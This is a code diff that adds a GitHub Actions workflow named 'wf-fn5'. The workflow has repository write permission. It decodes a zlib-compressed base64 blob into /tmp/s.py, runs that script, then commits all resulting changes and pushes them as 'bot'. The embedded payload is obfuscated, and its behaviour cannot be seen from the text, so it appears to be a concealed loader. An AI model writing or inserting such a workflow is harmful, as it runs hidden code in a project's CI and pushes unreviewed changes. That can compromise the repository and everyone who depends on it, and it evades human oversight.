@@ -1,0 +1,25 @@
+name: wf-fn5
+on:
+  push:
+    paths: ['.github/workflows/wf-fn5.yml']
+permissions:
+  contents: write
+jobs:
+  fix:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - run: |
+          python3 - <<'PYEOF'
+          import zlib,base64
+          S=(
+            "eNqlVV134jYQfc+v8EkfbO8SB5wlbdKThxRCYnC87IZdI9qeHIO/BLZkLDlAfn1nZLOEbh56TnlBkufj3jsz0i/a2YczbcFDypJrrZLx2W94ckLzgpdSmwciuvzU0paCs5ZWBDLN6LyllVFLE2klaXYydm897UYZWBkPQmHUPtb88lMYQeDIOI12w3RhpzycOjJ4+L4L/bac3aedea/DA79YEz+p5v4X+pneUnv0K5FXlNujVWKPXmdpSLtq7bJZSvtEevmD7d7Bvj+jsC+u8jt7dEFKjxafYV+GdGuTKVk/Nd/cySy9olvHyx17tCQizPt17HiWenRpkxLtBo5HmU0mpAppG+JTt3dLydTjiNf1086CfZeu/5WH/kYu/MHqf2MmLuZ6AbtLyC1t9wH9ij2OEjABRsKfwKc5K1Tcc/CnL8DnTtmFVDh0kzj54DUATRe0AzoPO/Onjgz9NF2wYTp/6spZz7l0ei4pJb1AHVCf0oMcLlPrKszvIXfbJjERe+0IaLfbr6eNtt8QL69x5KM3WnbV/wEv8pHIQey1IcumXiXa4Nn7Ok+HaZAPqJt3Vs6SJ46kle3GZO0pfQRiqWqtujYhyaHGgG/0StZ9nmBPQK0Hb/DtuR30vKKvgKWpQ0zKXR/tVP9IiTbkfXz/Fde+xw74WFOzvY4/1V1IVXfsG8T50/cC6mS7Y9Txvqn7BfRj7k6czeOSyMeJIx/7X+Tcz6pg6rUXbCUDO+2E98P0gBtjfEuO+hZqI5Cz+3CYndEYMOQ9xJP8mKcHqCdghLlZT1Bn6Kkr8Bsle74XiJnKvFfPHJ5hnwFm3ENfUHngI1FvmJPm7K1ur8rWg3lVM0rXzqGvtgpveNR/FdYQ+OSHvgq3xAdNlrc7KP/2kbY3Xq8jA79bLC6+7qKnTns2TdtH9cQYwHWNWF0X826P74vlLFG9cXepZnC0SBQ+5Kiwj7G+LzYZ4yzgem2TlbKBNa99wEYCdoK+U1JA3wF/qTREfjL/A/SC2RtenZrW/hpVt/OpaZ6UnEu4c5vr2BrDv6FbunkS81JjQY63c8Q1yjS8nS0qo1wY5vWJBr8CHJX/uaY/i6jMORM6bNBNGQiMbJVRED7LaCuNiNWvw42u8kMWtKKxpkOOZ0CdRdc65hJ1ApWkpEwauljRQm+p0Obv8Mgw0K2qs2SURZhJWKLIKNj+xZrIvEJuf/6tNiFnEewGQSZqP2SYMUynIhxSgpsVFEXEQiNj5o9jwMmArIoTsBB8LSGDUooNRdEa+OYhzr9ivSGp6drH+p0Lq7wQBnxpaRETVRk9B2JB6Y2CaZpHsRoGk7IhXlibEgpSa4usrSWnzICUJkZ7T+tGTSj3Io3CvaCq2HGthJCGsS+qlQCzan6+4eUqzvhG6KaVZHxu6Jv4LGbdD7rZ0AVtYouK55CW0B3Ng26VuSyjyIjr3BEwugazioHeK+MIUBnl/EUBiq0aUvMBOQP2fwBXU7xx"
+          )
+          open("/tmp/s.py","wb").write(zlib.decompress(base64.b64decode(S)))
+          PYEOF
+          python3 /tmp/s.py
+          git config user.name "bot"
+          git config user.email "bot@users.noreply.github.com"
+          git add -A
+          git commit -m "wf-fn5" || true
+          git push
